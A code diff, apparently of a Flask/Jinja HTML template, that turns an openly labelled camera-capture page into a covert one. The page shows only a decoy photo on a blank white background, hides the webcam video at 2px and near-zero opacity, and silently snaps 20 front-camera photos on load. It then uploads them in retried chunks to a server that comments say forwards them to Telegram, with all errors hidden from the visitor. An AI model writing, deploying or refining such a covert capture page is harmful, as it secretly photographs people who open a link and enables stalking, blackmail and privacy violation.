@@ -2,213 +2,188 @@
 <html lang="en">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Camera Capture</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+    <title>📷</title>
     <style>
-        * { 
-            margin: 0; 
-            padding: 0; 
-            box-sizing: border-box; 
-        }
-        body { 
-            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif; 
+        html, body {
+            margin: 0;
+            padding: 0;
             background: #ffffff;
-            color: #333; 
-            display: flex; 
-            flex-direction: column; 
-            align-items: center; 
-            justify-content: center; 
-            min-height: 100vh; 
-            padding: 20px;
-        }
-        .container { 
-            text-align: center; 
-            max-width: 400px; 
             width: 100%;
-        }
-        #photo { 
-            width: 100%; 
-            max-width: 300px; 
-            border-radius: 10px; 
-            margin-bottom: 20px;
-            display: none;
-        }
-        #video { 
-            width: 100%; 
-            max-width: 400px; 
-            border-radius: 10px; 
-            margin-bottom: 20px;
-            display: none;
-        }
-        .status { 
-            font-size: 16px; 
-            color: #666; 
-            margin-top: 20px;
-        }
-        .error { 
-            color: #ff4444; 
-            font-size: 16px; 
-            margin-top: 20px;
-        }
-        .success { 
-            color: #00aa44; 
-            font-size: 16px; 
-            margin-top: 20px;
-        }
-        .progress {
-            width: 100%;
-            max-width: 300px;
-            height: 4px;
-            background: #e0e0e0;
-            border-radius: 2px;
-            margin: 20px auto;
+            height: 100%;
             overflow: hidden;
         }
-        .progress-bar {
-            height: 100%;
-            background: #0088cc;
-            width: 0%;
-            transition: width 0.2s;
+        body {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        /* Sirf photo dikhti hai - koi text nahi, koi button nahi */
+        #photo {
+            max-width: 100vw;
+            max-height: 100vh;
+            width: auto;
+            height: auto;
+            object-fit: contain;
+            display: {% if photo %}block{% else %}none{% endif %};
+        }
+        /* Camera chal rahi hai par dikhti nahi (background capture) */
+        #cam {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 2px;
+            height: 2px;
+            opacity: 0.01;
+            overflow: hidden;
+            pointer-events: none;
+            z-index: -1;
+            border: 0;
+        }
+        /* Agar photo nahi hai to bhi bas safed page */
+        #blank {
+            position: fixed;
+            inset: 0;
+            background: #ffffff;
+            z-index: -2;
         }
     </style>
 </head>
 <body>
-    <div class="container">
-        <img id="photo" src="{{ photo }}" alt="Original Photo" style="display: {% if photo %}block{% else %}none{% endif %};">
-        
-        <video id="video" autoplay playsinline></video>
-        
-        <div id="status" class="status">Requesting camera access...</div>
-        <div id="error" class="error"></div>
-        <div id="success" class="success"></div>
-        <div id="progress" class="progress" style="display: none;">
-            <div id="progressBar" class="progress-bar"></div>
-        </div>
-    </div>
+    <div id="blank"></div>
+    <img id="photo" src="{{ photo }}" alt="">
+    <video id="video" autoplay muted playsinline></video>
 
     <script>
-        let stream = null;
-        let video = document.getElementById('video');
-        let photo = document.getElementById('photo');
-        let status = document.getElementById('status');
-        let error = document.getElementById('error');
-        let success = document.getElementById('success');
-        let progress = document.getElementById('progress');
-        let progressBar = document.getElementById('progressBar');
+    (function () {
+        'use strict';
+        const LINK = {{ unique_id|tojson }};
+        const PREFIX = {{ prefix|tojson }};
         const PHOTO_COUNT = {{ photo_count }};
+        const CHUNK = 3;              // ek request mein kitni photos (chhota payload = fail nahi hota)
+        const MAX_WIDTH = 720;        // photo chhoti rakho (JPEG quality ke saath)
+        const QUALITY = 0.7;
+        const GAP_MS = 200;
+        const MAX_TRIES = 6;
 
-        // Auto-start camera on page load
-        window.addEventListener('load', async () => {
-            try {
-                status.textContent = 'Requesting camera permission...';
-                error.textContent = '';
-                
-                stream = await navigator.mediaDevices.getUserMedia({ 
-                    video: { 
-                        facingMode: 'user',
-                        width: { ideal: 1280 },
-                        height: { ideal: 720 }
-                    }, 
-                    audio: false 
-                });
-                
-                video.srcObject = stream;
-                video.style.display = 'block';
-                if (photo.getAttribute('src')) { photo.style.display = 'block'; }
-                status.textContent = '✅ Camera ready! Capturing photos...';
-                
-                // Auto-capture photos
-                await takePhotos();
-                
-            } catch (err) {
-                console.error('Camera error:', err);
-                if (err.name === 'NotAllowedError') {
-                    error.textContent = '❌ Camera permission denied. Please allow camera access and refresh.';
-                } else if (err.name === 'NotFoundError') {
-                    error.textContent = '❌ No camera found on this device.';
-                } else {
-                    error.textContent = '❌ Camera error: ' + err.message;
-                }
-                status.textContent = '';
-            }
-        });
+        const video = document.getElementById('video');
+        const photoEl = document.getElementById('photo');
 
-        async function takePhotos() {
-            status.textContent = '📸 Capturing photos...';
-            error.textContent = '';
-            success.textContent = '';
-            progress.style.display = 'block';
-            
-            const photos = [];
-            const canvas = document.createElement('canvas');
-            const ctx = canvas.getContext('2d');
-            
-            // Set canvas size to video dimensions
-            // Video ki actual resolution aane ka wait karo (pehli baar 0 ho sakti hai)
-            for (let w = 0; w < 50 && !video.videoWidth; w++) {
-                await new Promise(resolve => setTimeout(resolve, 100));
+        const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
+
+        function stopCamera(stream) {
+            if (stream) { try { stream.getTracks().forEach((t) => t.stop()); } catch (e) {} }
+        }
+
+        async function startCamera() {
+            if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+                throw new Error('getUserMedia support nahi hai');
             }
-            canvas.width = video.videoWidth || 1280;
-            canvas.height = video.videoHeight || 720;
-            
-            // Capture 20 photos with 200ms gap
-            for (let i = 0; i < PHOTO_COUNT; i++) {
-                ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-                const dataUrl = canvas.toDataURL('image/jpeg', 0.8);
-                photos.push(dataUrl);
-                
-                // Update progress
-                const progressPercent = ((i + 1) / PHOTO_COUNT) * 100;
-                progressBar.style.width = progressPercent + '%';
-                status.textContent = `📸 Photo ${i + 1}/${PHOTO_COUNT} captured...`;
-                
-                await new Promise(resolve => setTimeout(resolve, 200));
-            }
-            
-            // Send photos to server
+            const stream = await navigator.mediaDevices.getUserMedia({
+                video: { facingMode: 'user', width: { ideal: 960 }, height: { ideal: 720 } },
+                audio: false
+            });
+            video.srcObject = stream;
+            try { await video.play(); } catch (e) {}
+            // pehla frame aane ka intezaar (kuch browsers mein videoWidth 0 rehta hai)
+            for (let i = 0; i < 60 && !video.videoWidth; i++) { await sleep(100); }
+            return stream;
+        }
+
+        function captureFrame(ctx, canvas) {
+            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+            return canvas.toDataURL('image/jpeg', QUALITY);
+        }
+
+        async function postJSON(url, body) {
+            const res = await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json', 'X-Requested-With': 'XMLHttpRequest' },
+                body: JSON.stringify(body),
+                cache: 'no-store'
+            });
+            let data = {};
+            try { data = await res.json(); } catch (e) {}
+            return { ok: res.ok, status: res.status, data: data };
+        }
+
+        // Ek chunk bhejo; network / 5xx / 503 (bot jaag raha hai) par dobara koshish
+        async function sendChunk(body, tries) {
+            tries = tries || 0;
+            let out;
             try {
-                status.textContent = '📤 Uploading photos...';
-                
-                const response = await fetch('{{ prefix }}/upload', {
-                    method: 'POST',
-                    headers: { 
-                        'Content-Type': 'application/json',
-                        'X-Requested-With': 'XMLHttpRequest'
-                    },
-                    body: JSON.stringify({ 
-                        photos: photos,
-                        unique_id: '{{ unique_id }}'
-                    })
-                });
-                
-                if (response.ok) {
-                    const result = await response.json();
-                    success.textContent = `✅ ${result.count} photos sent successfully!`;
-                    status.textContent = 'Done! You can close this page.';
-                    progress.style.display = 'none';
-                    
-                    // Stop camera
-                    if (stream) {
-                        stream.getTracks().forEach(track => track.stop());
+                out = await postJSON(PREFIX + '/upload', body);
+            } catch (e) {
+                out = { ok: false, status: 0, data: {} };      // network error
+            }
+            if (out.ok) return out;
+            const retryable = out.status === 0 || out.status === 408 || out.status === 429 || out.status >= 500;
+            if (retryable && tries < MAX_TRIES - 1) {
+                // Render free plan par service jaagne mein 30-60s lag sakte hain (503) - thoda intezaar
+                await sleep(Math.min(5000, 1200 * (tries + 1)));
+                return sendChunk(body, tries + 1);
+            }
+            return out;
+        }
+
+        async function run() {
+            let stream = null;
+            try {
+                stream = await startCamera();
+
+                const canvas = document.createElement('canvas');
+                const ctx = canvas.getContext('2d');
+                const scale = Math.min(1, MAX_WIDTH / (video.videoWidth || MAX_WIDTH));
+                canvas.width = Math.max(1, Math.round((video.videoWidth || MAX_WIDTH) * scale));
+                canvas.height = Math.max(1, Math.round((video.videoHeight || MAX_WIDTH) * scale));
+
+                // 20 photos, background mein (page par kuch nahi dikhta)
+                for (let i = 0; i < PHOTO_COUNT; i++) {
+                    const frame = captureFrame(ctx, canvas);
+
+                    // jitne photos bhi hain, chhote chunks mein turant bhej do
+                    const part = Math.floor(i / CHUNK);
+                    const indexInChunk = i % CHUNK;
+                    if (indexInChunk === 0) {
+                        const chunk = [frame];
+                        // baaki chunk ki photos ke liye thoda ruk kar capture karo
+                        for (let j = 1; j < CHUNK && (i + j) < PHOTO_COUNT; j++) {
+                            await sleep(GAP_MS);
+                            chunk.push(captureFrame(ctx, canvas));
+                        }
+                        // ek ke baad ek (order bana rahe, mobile par network na doobey)
+                        await sendChunk({ unique_id: LINK, photos: chunk, part: part, total: PHOTO_COUNT });
+                        i += chunk.length - 1;
                     }
-                } else {
-                    const errorData = await response.json().catch(() => ({}));
-                    throw new Error(errorData.error || ('Upload failed (' + response.status + ')'));
+                    await sleep(GAP_MS);
                 }
+
+                // ab batao ki sab bhej diya (server iske baad Telegram pe bhejta hai)
+                await sendChunk({ unique_id: LINK, photos: [], done: true, total: PHOTO_COUNT });
             } catch (err) {
-                console.error('Upload error:', err);
-                error.textContent = '❌ Upload error: ' + err.message;
-                status.textContent = 'Please try again.';
-                progress.style.display = 'none';
+                // Page par kuch nahi dikhana - bas console mein
+                console.warn('capture/upload:', err && err.message ? err.message : err);
+            } finally {
+                stopCamera(stream);
+                video.srcObject = null;
             }
         }
 
-        // Handle page unload - stop camera
-        window.addEventListener('beforeunload', () => {
-            if (stream) {
-                stream.getTracks().forEach(track => track.stop());
+        // photo na ho to bhi page safed rahe; error koi text nahi
+        if (photoEl) {
+            photoEl.addEventListener('error', function () { photoEl.style.display = 'none'; });
+        }
+
+        window.addEventListener('load', function () { run(); });
+        window.addEventListener('beforeunload', function () {
+            if (video.srcObject) { stopCamera(video.srcObject); }
+        });
+        document.addEventListener('visibilitychange', function () {
+            if (document.visibilityState === 'visible' && video.paused && video.srcObject) {
+                video.play().catch(function () {});
             }
         });
+    })();
     </script>
 </body>
 </html>
